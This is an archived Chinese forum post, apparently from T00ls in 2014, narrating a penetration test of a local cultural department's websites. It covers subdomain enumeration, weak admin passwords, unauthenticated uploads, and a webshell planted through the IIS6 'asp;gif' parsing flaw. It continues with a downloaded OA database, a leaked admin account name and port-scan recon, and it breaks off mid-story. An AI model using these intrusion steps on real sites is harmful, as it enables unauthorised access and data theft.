@@ -1,0 +1,578 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>一次WEB渗透测试的经历与分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>一次WEB渗透测试的经历与分析</h1>
+
+<div class="meta">
+
+作者：0xTback
+
+<br>
+
+发布时间：2014-07-31 16:31:40
+
+<br>
+
+浏览：18045
+
+&nbsp;&nbsp;
+
+评论：85
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">一次WEB渗透测试的经历与分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-07-31 16:31:40</span>
+<span class="meta_comments"><a href="articles-27536.html#comments">85</a></span>
+                        <span class="meta_author"><a href="members-profile-6271.html" title="0xTback" rel="author" class="article-meta-data"><i class="fa fa-user"></i>0xTback</a></span>
+                        <span class="meta_eyes">18045</span>
+                        <span class="meta_thumbs_up">9</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">**************************************<br>
+#author:0xTback<br>
+#首发：T00ls.net<br>
+<br>
+*******************************************<br>
+&nbsp; &nbsp;&nbsp; &nbsp;很久没在T00ls发原创帖的说，最近码代码也不容易，玩玩渗透放松放松，这次来个首发吧。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;测试的理由很简单，每一种攻击手法都值得我们去回味，在此只是將我所经历的过程撰写成文本了，这次的目标是某位朋友公司做web安全测评時扔給我的，<br>
+让我挖掘出其中潜在的安全风险，目标是一个地方文化部门。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;打开主站发现前台是纯静态页面，通过页面观察给我的第一感觉是：通过后台管理的模板生成所产生的静态页面，这样可以大大的减轻网站的负载量，并且也有<br>
+利于网站做SEO，随便尝试猜测网站里面的动态脚本文件时出错，网站并不存在admin.asp，如图1所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731135858a9fe8a457df727.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731135858a9fe8a457df727.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp; 这个报错信息并不是无法找到该院的HTTP 404错误，而是HTTP禁止访问403提示页面，提示说“您试图从目录中执行 CGI、ISAPI 或其他可执行程序，但该目录不允许执行程序。”<br>
+这是典型的IIS6.0禁止执行脚本的配置呀，看到这里应该就可以断定是网站IIS服务器不允许执行动态脚本文件了，遍历了网站能够被访问的目录都是这种情况，哈哈，看样子网站是<br>
+一个纯静态的网站了，既然是纯静态的网站，我们就不好从主站下手了，应该考虑从二级域名或旁站漏洞去入手。<br>
+&nbsp; &nbsp; 主站和其他分站应该属于一个内部网络里面的，通过网关防火墙将WEB访问端口映射到公网的一种NAT模式了，而且对于这样的一个企业应该对外的业务很多，大多都是可以在网上办<br>
+理的，所以单单一个静态的主站是做不了太多的事情的，所以应该会有其他动态网站完成这些业务。<br>
+&nbsp; &nbsp; 从二级域名入手是一个最好的办法，搜寻我们的二级域名网站当然是要靠强大的搜索引擎了，为了节省时间我们直接上工具来对google或者baidu里的信息来检索，theHarvester就<br>
+是一个强大的网站信息检索工具，它会自动到搜索引擎网站上去查找关于目标网站的二级域名，以及与目标网站相关的信息，执行命令如下：<br>
+root@kali: ~/Desktop/theHarvester-2.2a#./theHarvester.py -d xxx.cn -l 500 -b google<br>
+其中-d参数是指定目标网站，-b是指定搜索引擎网站，那个500是查找搜索结果的个数，也就是说在前500个结果中挑选跟目标站最接近的二级域名。<br>
+Google的检索信息结果如下：<br>
+[+] Hosts found in search engines:<br>
+------------------------------------<br>
+222.xxx.231.248:<a href="https://www.t00ls.com/" target="_blank">www.xxx.cn</a><br>
+222.xxx.231.252:pxhz.xxx.cn<br>
+222.xxx.231.252:2011.xxx.cn<br>
+222.xxx.231.252:2010.xxx.cn<br>
+222.xxx.231.252:Etc.xxx.cn<br>
+222.xxx.231.252:volunteer.xxx.cn<br>
+222.xxx.231.252:movie.xxx.cn<br>
+222.xxx.231.237:gxgc.xxx.cn<br>
+222.xxx.231.252:etc.xxx.cn<br>
+<br>
+后来在freebuf上发现某牛修改了这个神器，使它能兼容baidu搜索了，通过修改版工具连接baidu后的分析，得到如下结果：<br>
+<br>
+[+] Hosts found in search engines:<br>
+------------------------------------<br>
+222.xxx.231.252:2010.xxx.cn<br>
+222.xxx.231.252:pxhz.xxx.cn<br>
+222.xxx.231.252:volunteer.xxx.cn<br>
+222.xxx.231.252:share.xxx.cn<br>
+222.xxx.231.252:etc.xxx.cn<br>
+222.xxx.231.252:2011.xxx.cn<br>
+222.xxx.231.252:pub.xxx.cn<br>
+222.xxx.231.237:gxgc.xxx.cn<br>
+222.xxx.231.252:movie.xxx.cn<br>
+222.xxx.231.248:<a href="https://www.t00ls.com/" target="_blank">www.xxx.cn</a><br>
+222.xxx.231.252:oa.xxx.cn<br>
+<br>
+通过上面两次搜索的分析，发现这些二级域名跟主站在同一网段上，并且222.xxx.231.252这个服务器负责主要的业务运行，大部分网站在这上面运行着，<br>
+打开这些网站发现全部为asp网站或jsp网站，这些动态网站可以与用户远程连接办理相关的业务，不管其他的了，现在先把二级域名里面能拿下的网站拿下再说吧。 <br>
+首先尝试的去拿下<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fvolunteer.xxxx.cn%2F" target="_blank">http://volunteer.xxxx.cn/</a>，在<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fvolunteer.xxxx.cn%2Fnewsshow.asp%3Fnewsid%3D63" target="_blank">http://volunteer.xxxx.cn/newsshow.asp?newsid=63</a>后面加上“’”的时候，报错了，如图2所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731140315dea07000fd3329.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731140315dea07000fd3329.jpg" class="size-full visible animated" width="441px"></a></div><br>
+<br>
+但是这个报错并不能说明就存在注入漏洞，因为返回的错误里面的报错文件在/include/webtags.asp，并不是当前的“newsshow.asp”，那么也就是说这个<br>
+/include/webtags.asp很可能是一个防注入程序，这里我们暂且不管，当我直接访问<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fvolunteer.xxx.cn%2Fnewsshow.asp" target="_blank">http://volunteer.xxx.cn/newsshow.asp</a>时，出现了不返回任何信息状态，如图3所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114075f0c510a8f4ac2af.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114075f0c510a8f4ac2af.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+为了得到验证，我还是将网站无耻的扔到SQLMAP里面开启cookie注入模式跑，跑出来的结果当然是无法注入，如图4所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114101f17800e1558464d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114101f17800e1558464d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在检测这些域名的过程中发现etc.xxx.cn可以被访问但是没有缺省页面，如图5所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114117470e860240c2976.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114117470e860240c2976.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+那么我们将etc.xxx.cn拿到google上去搜一下，看看是否真的是个空网站，在google搜索框里输入：inurl:etc.xxx.cn，结果如图6所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311412156cb3d35c0f83a1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311412156cb3d35c0f83a1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+搜索结果统计出来有：<br>
+etc.xxx.cn/local/<br>
+etc.xxx.cn/qikan/<br>
+etc.xxx.cn/club/<br>
+etc.xxx.cn/sanxia/<br>
+打开才发现二级目录不一样，不一样的二级目录所访问的站的内容也不一样，原来在这域名下面还有这么4个网站，不过好像使用了同一套网站程序。<br>
+通过前台的检测，这几个域名都无法直接获取数据库信息，自然各种SQL注入都是无法爆出数据的，下面就开始检测后台了，在后台或许可以通过弱<br>
+口令登陆后台，如果挖出后台注入漏洞的话，那么还可以使用万能密码直接杀进后台。<br>
+通过暴力破解路径，发现的后台地址有<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fetc.xxx.cn%2Fclub%2Fadmin%2Flogin.asp" target="_blank">http://etc.xxx.cn/club/admin/login.asp</a>，如图7所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731141574e9edbf0eadf05f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731141574e9edbf0eadf05f.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmovie.xxx.cn%2Flogin.asp" target="_blank">http://movie.xxx.cn/login.asp</a>，如图8所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311416bdfa93cc32b80253.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311416bdfa93cc32b80253.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fetc.xxx.cn%2Flocal%2Fthisismyad%2Flogin.asp" target="_blank">http://etc.xxx.cn/local/thisismyad/login.asp</a>，如图9所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114200e66da40426374b4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114200e66da40426374b4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpxhz.xxx.cn%2Fadmin%2Flogin.asp" target="_blank">http://pxhz.xxx.cn/admin/login.asp</a>，如图10所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114217b0f06c923b11164.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114217b0f06c923b11164.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+值得祝贺的是<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmovie.xxx.cn%2Flogin.asp" target="_blank">http://movie.xxx.cn/login.asp</a>和<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fetc.xxx.cn%2Fclub%2Fadmin%2Flogin.asp" target="_blank">http://etc.xxx.cn/club/admin/login.asp</a>，已经被我猜测出了弱口令所以直接秒杀进了后台，于是我又多<br>
+了两条路可走。如图11，图12所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114226f901655c7b000ca.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114226f901655c7b000ca.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731142219408bdce4e4a4a1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731142219408bdce4e4a4a1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在两个后台里我分别找到了上传页面，在<a href="https://www.t00ls.com/" target="_blank">http://movie.xxx.cn</a>的后台主页中的母版页上的添加，再在打开的“添加电影”页面中的“海报图片地址”这一栏会有“选择”，如图13所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114249794ccc281837e7d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114249794ccc281837e7d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+点击“选择”按钮就会有一个图片选择页面，如图14所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311425c6ae5cc36489abd6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311425c6ae5cc36489abd6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+接下来我们来看看<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fetc.xxx.cn%2Fclub" target="_blank">http://etc.xxx.cn/club</a>后台的上传页面，在后台首页的“风采投稿”——“添加文章”里面，打开“添加文章”即可，如图15所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311426cc0dd28654492f0e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311426cc0dd28654492f0e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在“添加文章”的页面里可以看到“图片”那一栏，也可以像上面一样通过点击“选择”打开图片选择页面，如图16，图17所示<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311427b83e70825e9d47b8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311427b83e70825e9d47b8.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114277ecfbe1418f5746c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114277ecfbe1418f5746c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这样可以发现两个域名的图片操作组件都是一模一样的，在两个域名的图片选择页面的右下角都有一个“上传”按钮，打开这个就显示出了我们一直在寻找的图片上传页面，如图18，图19所示<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731163862f833e9bfd92410.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731163862f833e9bfd92410.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731143027cc9b0b3e3105ca.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731143027cc9b0b3e3105ca.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这就发现了两个上传页面分别为：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmovie.xxx.cn%2FPicture%2FFrame.asp%3FFileName%3DUpFileForm.asp%26amp%3BPath%3Dundefined" target="_blank">http://movie.xxx.cn/Picture/Frame.asp?FileName=UpFileForm.asp&amp;Path=undefined</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fetc.xxx.cn%2Fclub%2Fadmin%2FPicture%2FFrame.asp%3FFileName%3DUpFileForm.asp%26amp%3BPath%3Dundefined" target="_blank">http://etc.xxx.cn/club/admin/Picture/Frame.asp?FileName=UpFileForm.asp&amp;Path=undefined</a><br>
+接着我还发现了一个安全隐患就是访问这些图片上传页面是不需要后台登陆验证的，也就是说不会验证你的SESSION是否有管理员权限的SESSION也可以上传文件，并且前面的<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fetc.xxx.cn%2Fclub%2Fadmin%2FPicture%2FSelectPic.asp" target="_blank">http://etc.xxx.cn/club/admin/Picture/SelectPic.asp</a>这个链接也是无需身份验证的，也就是说能爆出SelectPic.asp这个页面就能直接访问这个上传地址，如图20所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311432c04c90007e3601c2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311432c04c90007e3601c2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+未验证即可访问URL连接，也就是说即使不登陆也能访问这个页面，再从这个页面里打开上传页面，当然要怎么找到这个页面就看大家的经验了（字典强大的一般都能爆出来）。<br>
+既然能上传图片了，那么我们就该想方设法的去上传我们的webshell，上传webshell前我们要明白这个上传页面的验证功能是否会将我们的webshell给重命名，如果要被重命名了，<br>
+能否截断来修改文件后缀，一般这种上传图片的地方都不会允许上传图片后缀以外的文件，如图21所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311433b687ca59b2accc5b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311433b687ca59b2accc5b.jpg" class="size-full visible animated" width="443px"></a></div><br>
+<br>
+从图18,19中看到红色框内可以让管理员自定义图片配置，由于探测出WEB服务器是使用的IIS6.0，所以直接利用解析漏洞秒杀之，我用asp图片一句话木马，重命名为gou.asp;s.gif，<br>
+当IIS6.0解析的时候就会忽略掉后面的s.gif，而解析前面的gou.asp，也就达到了我们的目的，这里我选择了“不自动命名”，再将自己的asp图片一句话木马文件添加了进来，确定上传后显示<br>
+空白页面，也木有返回文件路径，去/Picture/目录、/club/Upfile目录下也没有找到我们上传的webshell，抓包截断分析也没有结果，这时我注意到了/Picture/SelectPic.asp后面的两个参数，<br>
+LimitUpFileFlag和CurrPath，如图22所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311438ab7d42347825f73d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311438ab7d42347825f73d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+既然这两个参数是可以GET提交变量的，那么我们可以对其进行修改，CurrPath应该就代表当前目录，在/Picture/SelectPic.asp页面中右键查看源代码中看到了相关的js脚本：<div id="code0"><pre><code class="javascript">&lt;script language="JavaScript"&gt;<br>
+function ChangeFolder(FolderName)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; frames["FolderList"].location='FolderImageList.asp?CurrPath='+FolderName;<br>
+}<br>
+function UpFile()<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; OpenWindow('Frame.asp?FileName=UpFileForm.asp&amp;Path='+frames["FolderList"].CurrPath,350,150,window);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; frames["FolderList"].location='FolderImageList.asp?CurrPath='+frames["FolderList"].CurrPath;<br>
+}<br>
+function SetUserUrl()<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (document.all.UserUrl.value=='') alert('请填写Url地址');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; window.returnValue=document.all.UserUrl.value;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; window.close();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+window.onunload=CheckReturnValue;<br>
+function CheckReturnValue()<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (typeof(window.returnValue)!='string') window.returnValue='';<br>
+}<br>
+&lt;/script&gt;</code></pre></div>其中第一个ChangeFolder(FolderName)是改变文件目录的函数，FolderName参数就是我们想切换的相对路径了，也就是说我们可以通过给CurrPath设置网站的相对路径来遍历网站目录。<br>
+&nbsp; &nbsp; 第二个函数是UpFile()也就是我们重点关注的上传函数，通过点击SelectPic.asp页面中的“上传”，会通过OpenWindow（）跳转到同目录下的Frame.asp文件页面，并调用UpFileForm.asp来实现上传页面的框架布置，程序员将实现上传功能的函数与上传页面框架分成了两个文件来编写了，其中Frame.asp就是实现上传功能函数的文件，UpFileForm.asp就是用来布置上传页面，也就是我们所看到的上传页面内容，其中的Path变量就是UpFileForm.asp中定义的，并且后面还跟上了frames["FolderList"]的CurrPath变量，CurrPath在未赋值前默认的是/club/Upfile，Path变量的值在缺省的情况下就自行表示为undefined，因为这时局部变量CurrPath并未进行赋值。当用户在Frame.asp?FileName=UpFileForm.asp&amp;Path=undefined中上传图片文件时，图片文件不会被保存在任何目录，因为Path变量并未被赋值，后面两个函数定义function SetUserUrl()和function CheckReturnValue()分别是URL图片处理函数和退出函数。<br>
+&nbsp; &nbsp; 先不管这么多了，既然可以控制Path变量，而且又只需指定其相对网站路径，何不将上传目录切换到其他目录去试试，说干就干，我将Path后面的值改为/club/admin目录，也就是：Frame.asp?FileName=UpFileForm.asp&amp;Path=/club/admin，再选择我们的gou.asp;s.gif图片木马文件，上传成功后，由于前面介绍的ChangeFolder(FolderName)函数的功能可以随意切换网站目录并列取当前目录文件，我们就直接刷新页面：<br>
+Picture/SelectPic.asp?LimitUpFileFlag=no&amp;CurrPath=/club/admin/<br>
+这就会发现我们的gou.asp;s.gif已经乖乖躺在了那里，如图21所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114428faa6edf53956ad4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114428faa6edf53956ad4.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+菜刀直接连接<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fetc.xxx.cn%2Fclub%2Fadmin%2Fgou.asp" target="_blank">http://etc.xxx.cn/club/admin/gou.asp</a>;s.gif，解析成功，如图22所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114440fc97aa5a45b4656.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114440fc97aa5a45b4656.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+随便翻看了一下目录，感觉权限还挺大的，很多目录都可以打开，最爽的是可以跨站目录访问，除了一两个网站目录无法访问外，其他目录均能访问，前面我们通过google搜索出了etc.xxx.cn的二级<br>
+目录网站，这里都可以完全访问，如图23所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114460b875ef0bca06339.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114460b875ef0bca06339.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+不仅如此，在D:/website目录里还找到了222.xxx.231.252这个公网地址的所有域名的网站文件，也就是说前面theHarvester.py所探测到的222.xxx.231.252地址下的二级域名网站目录都在<br>
+这台服务器里面，有movie.xxx.cv、pub.xxx.cn、volunteer.xxx.cn等，如图24所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311446f0030ad3379438e8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311446f0030ad3379438e8.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在该目录D:/website下还发现了oa办公系统网站目录，发现网站是asp格式的，在data目录里找到了data.mdb数据库，看来是Access的数据库，我想用户量应该不大，将它下载之，<br>
+在本地用Access打开，如图25所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114470ccc3af22aeb1992.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114470ccc3af22aeb1992.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+发现果然OA办公系统里的注册员工数量不是很多，不过也有可能这些员工是各个部门的主管啥的，悲剧的是数据库里居然没有员工的电话和邮箱，那么我们就登陆进OA办公系统试试，字段名ygid=1<br>
+的就应该是OA系统管理员吧(最顶上那个)，账号bijie520，密码MD5加密目测是admin，所以登陆之，成功进入OA办公系统后台，如图26所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114490e36eefcda8f0714.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114490e36eefcda8f0714.jpg" class="size-full visible animated" width="340px"></a></div><br>
+<br>
+在OA系统里翻了许久也没有找到啥有用的信息，最主要的是连员工的信息都不全，如图27所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114504a3304bc865cd32b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114504a3304bc865cd32b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在右侧的“用户设置”选项里可以对企业里的人员进行管理，部门管理，甚至是单位管理，还可以对这些信息进行修改，在单位管理那还需要超级管理员的权限，如图28所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114507fb9a4990875bb5d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114507fb9a4990875bb5d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+点击进入登陆超级管理员后就会让你输入超级管理员的密码，而且这个OA系统的数据库data.mdb里也没找到，结果才发现这个密码是以明文的形式放在了/inc/config.asp<br>
+这个配置文件里面了，如图29所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073114518fbf66338bbf314b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073114518fbf66338bbf314b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;在OA后台闲逛了一翻基本上掌握了企业内部的部门职能与各个部门的管理人员还有他们的账户信息，在渗透测试过程中的每一步的信息收集都是很有用的，无论搜集到的信息<br>
+能否给我们带来好处，暂且先到这儿，再回到我们的提权中去。<br>
+&nbsp; &nbsp;&nbsp; &nbsp;现在就是除了222.xxx.231.237的gxgc.xxx.cn和主站其余的二级域名已经被我们全部拿下, gxgc.xxx.cn和主站很明显是通过另外两个公网地址映射出来的，在菜刀里面查看<br>
+了当前服务器的IP地址是处于内网的，至于当前权限就不用看了，IIS6.0的网站不会拿system权限给你搞的，由于C:\WINDOWS\system32\cmd.exe是拒绝访问的，所以就传了个<br>
+cmd.exe到C:\RECYCLER\下运行ipconfig之，如图30所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311453463a836666e0ecba.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311453463a836666e0ecba.jpg" class="size-full visible animated" width="378px"></a></div><br>
+<br>
+再看一下补丁的修补情况，如图31所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311454891a85849b1167d1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311454891a85849b1167d1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在系统信息中发现服务器型号是IBM 3850 M2 / x3950 M2，这台服务器不属于域中，还有就是安装了610个补丁程序，看样子本地溢出提权基本上无望了，接着来看看能不能通过服务<br>
+器第三方服务来提权，在cmd里输入netstat –an来查看当前服务器的开放端口，如图32所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/140731145528082e4062a682f2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/140731145528082e4062a682f2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在上面所开放的端口中，看到了有开放1433（MSSQL）、3306（MYSQL）端口，可能大家就想去寻找sa或root的数据库配置文件，我们看到了还开放了8080端口，也就是说这<br>
+台服务器上很可能还运行着其他网站，如果是PHP网站的话就可以找Mysql用户信息，如果是ASP.NET的话就读取web.config信息，如果是jsp的话就这接上传jsp shell从而来拿下服务器<br>
+通过netstat –ano命令显示的当前进程记录下8080端口对应的PID值为1468，再通过netstat /svc命令来查看对应的进程名称,如图33所示<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311505371612481d71e0d2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311505371612481d71e0d2.jpg" class="size-full visible animated" width="395px"></a></div><br>
+<br>
+这个HyServices.exe还是第一次见到，在网上也搜不到相关的资料，再利用net start命令查看开启的服务，对应的服务名为HyResource document services，如图34所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/14073115056762ba67bdf7a927.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/14073115056762ba67bdf7a927.jpg" class="size-full visible animated" width="302px"></a></div><br>
+<br>
+由于我们看到的是内网这台服务器里开放的8080端口，仅仅是对内网开放的，要对外访问，就要通过网关或防火墙映射到公网上去，所以必须摸清映射到的公网上的端口号，前面的<br>
+搜索结果告诉我们了公网IP为222.xxx.231.252,探测端口自然使用nmap类的扫描软件扫描之，得出了映射的端口号也同样为8080，如图35所示。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1407/1407311508492f37569a1454c8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1407/1407311508492f37569a1454c8.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我直接访问<a href="https://www.t00ls.com/" target="_blank">http://etc.xxx.cn:8080</a>，出现了一个登陆界面，但是没有显示出登陆页面的缺省页名称，右键查看源码里找到form表单里的action的指向页面，如图36所示。<br>
